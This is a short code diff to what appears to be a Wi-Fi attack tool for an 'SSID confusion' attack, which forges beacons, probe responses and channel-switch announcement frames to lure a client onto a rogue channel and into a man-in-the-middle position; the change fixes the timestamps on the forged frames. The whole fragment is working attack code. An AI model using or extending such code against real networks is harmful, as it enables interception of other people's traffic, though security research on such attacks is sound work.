@@ -25,6 +25,8 @@ void SsidConfusion::run(RunStatus &rs, int timeout_sec) {
     probe_resp = std::make_unique<Dot11ProbeResponse>(beacon_to_probe_resp(*confused_beacon, netconfig.rogue_channel));
 
 	csa_frames = CSA_attack::get_CSA_frames(ap.get(SK::mac), netconfig.real_channel, netconfig.rogue_channel, beacon, sta.get(SK::mac), true);
+	csa_ap_tsf0 = beacon->timestamp();
+	csa_capture_time = steady_clock::now();
     Dot11Beacon legacy_beacon = expected_vht_beacon_attack::build_legacy_beacon(*beacon);
 
     // BPF: AP + client traffic only
@@ -87,7 +89,7 @@ void SsidConfusion::run(RunStatus &rs, int timeout_sec) {
                 static_cast<uint64_t>(duration_cast<microseconds>(steady_clock::now() - start).count()));
             send_to_rogue(*confused_beacon);
             if(client_state.get_state() < ClientState::GotMitm) {
-                CSA_attack::update_time_CSA_frames(csa_frames);
+                CSA_attack::update_time_CSA_frames(csa_frames, csa_ap_tsf0, csa_capture_time);
             	for(auto &csa_frame : csa_frames) {
             		send_to_real(csa_frame);
             		//interruptible_sleep(milliseconds(100)); //TODo
